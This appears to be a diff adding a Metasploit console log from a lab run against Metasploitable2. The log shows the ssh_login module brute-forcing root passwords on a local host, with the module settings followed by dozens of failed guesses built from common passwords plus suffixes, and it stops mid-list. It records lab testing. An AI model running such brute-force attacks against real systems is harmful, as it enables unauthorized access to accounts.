@@ -1,0 +1,82 @@
+[1m[34m[*][0m Spooling to file /home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/logs/B02_ssh_root.log...
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/B02_ssh_root.rc)> use auxiliary/scanner/ssh/ssh_login
+[0mresource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/B02_ssh_root.rc)> set RHOSTS 192.168.153.136
+[0mRHOSTS => 192.168.153.136
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/B02_ssh_root.rc)> set RPORT 22
+[0mRPORT => 22
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/B02_ssh_root.rc)> set STOP_ON_SUCCESS false
+[0mSTOP_ON_SUCCESS => false
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/B02_ssh_root.rc)> set VERBOSE true
+[0mVERBOSE => true
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/B02_ssh_root.rc)> set THREADS 4
+[0mTHREADS => 4
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/B02_ssh_root.rc)> set USERNAME root
+[0mUSERNAME => root
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/B02_ssh_root.rc)> set PASS_FILE /home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/wordlists/big.txt
+[0mPASS_FILE => /home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/wordlists/big.txt
+resource (/home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/rc/B02_ssh_root.rc)> run
+[0m[1m[34m[*][0m 192.168.153.136:22 - Starting bruteforce
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:msfadmin'
+[1m[33m[!][0m No active DB -- Credential data will not be saved!
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:msfadmin1'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:msfadmin12'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:msfadmin123'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:msfadmin1234'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:msfadmin2024'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:msfadmin2025'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:msfadmin!'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:msfadmin@'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:msfadmin#'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:password'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:password1'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:password12'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:password123'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:password1234'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:password2024'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:password2025'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:password!'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:password@'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:password#'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:123456'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:1234561'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:12345612'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:123456123'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:1234561234'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:1234562024'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:1234562025'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:123456!'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:123456@'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:123456#'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:root'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:root1'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:root12'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:root123'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:root1234'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:root2024'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:root2025'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:root!'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:root@'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:root#'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:admin'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:admin1'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:admin12'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:admin123'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:admin1234'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:admin2024'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:admin2025'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:admin!'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:admin@'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:admin#'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:tomcat'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:tomcat1'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:tomcat12'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:tomcat123'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:tomcat1234'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:tomcat2024'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:tomcat2025'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:tomcat!'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:tomcat@'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:tomcat#'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:postgres'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:postgres1'
+[1m[31m[-][0m 192.168.153.136:22 - Failed: 'root:postgres12'
